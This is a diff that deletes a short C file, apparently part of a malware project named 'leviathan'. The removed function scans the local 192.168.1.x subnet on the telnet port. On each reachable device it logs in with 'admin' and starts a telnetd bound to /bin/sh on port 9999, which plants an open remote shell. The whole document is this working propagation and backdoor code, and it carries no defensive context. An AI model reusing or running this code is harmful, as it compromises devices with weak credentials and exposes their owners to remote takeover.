@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void dv_telnet(void){for(int i=1;i<255;i++){char ip[16];snprintf(ip,16,"192.168.1.%d",i);SOCKET s=socket(AF_INET,SOCK_STREAM,0);struct sockaddr_in a={AF_INET,htons(23)};a.sin_addr.s_addr=inet_addr(ip);struct timeval tv={0,300000};setsockopt(s,SOL_SOCKET,SO_RCVTIMEO,(char*)&tv,sizeof(tv));if(connect(s,(struct sockaddr*)&a,sizeof(a))==0){send(s,"admin\r\n",7,0);Sleep(100);send(s,"telnetd -l /bin/sh -p 9999\r\n",28,0);}closesocket(s);}}
